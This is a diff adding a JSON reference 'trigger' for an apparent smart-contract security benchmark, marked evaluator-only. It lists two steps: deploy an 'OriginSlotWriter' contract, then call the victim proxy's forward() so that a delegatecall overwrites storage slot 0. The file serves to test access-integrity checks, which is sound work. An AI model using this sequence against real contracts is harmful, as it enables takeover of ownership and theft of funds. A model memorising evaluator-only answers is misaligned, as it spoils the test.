@@ -1,0 +1,25 @@
+{
+  "author": "hand-authored reference trigger (Member 1)",
+  "description": "EVALUATOR-ONLY. Delegatecall a slot-0 writer through forward().",
+  "evaluator_only": true,
+  "property_id": "ACCESS-INTEGRITY-02",
+  "proposal_id": "ref:case:sb-proxy:v1",
+  "schema": "amasca.proposal/v1",
+  "steps": [
+    {
+      "args": [],
+      "contract": "OriginSlotWriter",
+      "op": "deploy",
+      "source": "OriginSlotWriter.sol"
+    },
+    {
+      "args": [
+        "$deployed:0",
+        "0xdd365b8b"
+      ],
+      "function": "forward(address,bytes)",
+      "op": "call",
+      "to": "$victim"
+    }
+  ]
+}
